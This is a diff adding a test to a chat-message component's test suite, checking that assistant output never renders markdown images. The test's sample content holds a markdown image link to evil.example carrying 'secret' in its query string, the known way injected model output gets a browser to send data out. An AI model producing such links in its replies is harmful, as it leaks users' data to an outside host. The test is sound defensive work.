@@ -22,6 +22,14 @@ describe('ChatMessage', () => {
     expect(screen.getByText('취소').tagName).toBe('DEL')
   })
 
+  it('never renders images, so model output cannot make the browser fetch a URL', () => {
+    const content = '앞 ![leak](https://evil.example/x.png?d=secret) 뒤'
+    const { container } = render(<ChatMessage message={{ id: 'a', role: 'assistant', content }} />)
+    expect(container.querySelector('img')).toBeNull()
+    expect(container.innerHTML).not.toContain('evil.example')
+    expect(screen.getByText(/앞/)).toBeInTheDocument()
+  })
+
   it('shows the user question as plain text, not markdown', () => {
     render(<ChatMessage message={{ id: 'u', role: 'user', content: '**굵게?**' }} />)
     expect(screen.getByText('**굵게?**')).toBeInTheDocument()
